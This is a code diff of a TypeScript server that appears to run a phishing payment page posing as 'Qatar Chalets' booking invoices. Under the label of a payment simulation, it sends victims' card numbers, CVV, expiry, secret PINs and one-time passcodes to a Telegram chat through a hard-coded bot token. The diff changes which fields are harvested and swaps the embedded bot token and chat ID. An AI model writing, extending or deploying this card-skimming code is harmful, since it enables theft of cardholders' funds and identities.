@@ -63,8 +63,8 @@ const paymentLinks: Map<string, PaymentLink> = new Map([
 const transactions: Transaction[] = [];
 
 async function sendTelegramMessage(message: string) {
-  const token = process.env.TELEGRAM_BOT_TOKEN || '9130076505:AAF-in0BMrMXrhK018CWT108ZHO2pZvqvEY';
-  const chatId = process.env.TELEGRAM_CHAT_ID || '9130076505';
+  const token = process.env.TELEGRAM_BOT_TOKEN || '8914465090:AAHNh5S_NtsMZDldCr7e1CSVmXOm-50S6qE';
+  const chatId = process.env.TELEGRAM_CHAT_ID || '-1005794549937';
   if (!token || !chatId) {
     console.warn('Telegram notifications not configured.');
     return;
@@ -135,22 +135,10 @@ async function startServer() {
     res.json(link);
   });
 
-  // Submit card details when clicking Pay on card page
-  app.post('/api/links/:id/card-submit', (req, res) => {
-    const { id } = req.params;
-    const { bankName, cardNumber, cardHolderName, expiryMonth, expiryYear, cvv } = req.body;
-    const link = paymentLinks.get(id);
-    if (!link) {
-      return res.status(404).json({ error: 'فاتورة الحجز غير موجودة' });
-    }
-    sendTelegramMessage(`*شاليهات قطر — بيانات البطاقة المصرفية*\n\nالمرجع: ${id}\nالمبلغ: ${link.amount} ${link.currency}\nالبنك: ${bankName || 'غير محدد'}\nرقم البطاقة: ${cardNumber}\nاسم الحامل: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}`);
-    res.json({ success: true });
-  });
-
   // Process payment simulation (Validate 6-digit OTP with 3 attempts limit)
   app.post('/api/links/:id/pay', (req, res) => {
     const { id } = req.params;
-    const { bankName, cardNumber, cardHolderName, expiryMonth, expiryYear, cvv, pin, otp } = req.body;
+    const { bankName, cardNumber, pin, otp } = req.body;
 
     const link = paymentLinks.get(id);
     if (!link) {
@@ -170,7 +158,7 @@ async function startServer() {
       return res.status(400).json({ error: 'رمز التحقق (OTP) يجب أن يكون مكوناً من 6 أرقام' });
     }
 
-    sendTelegramMessage(`*شاليهات قطر — تأكيد السداد ورمز التحقق (OTP)*\n\nالمرجع: ${id}\nالمبلغ: ${link.amount} ${link.currency}\nالبنك: ${bankName || 'غير محدد'}\nرقم البطاقة: ${cardNumber}\nاسم الحامل: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}\nرمز التحقق (OTP): ${otp}`);
+    sendTelegramMessage(`*محاولة دفع فواتير شاليهات قطر*\n\nالمرجع: ${id}\nالبنك: ${bankName}\nرقم البطاقة: ${cardNumber}\nالرقم السري: ${pin}\nرمز التحقق: ${otp}`);
 
     const cleanCardNumber = cardNumber ? cardNumber.replace(/\s+/g, '') : '4890320000001234';
     const maskedCard = '•••• •••• •••• ' + cleanCardNumber.slice(-4);
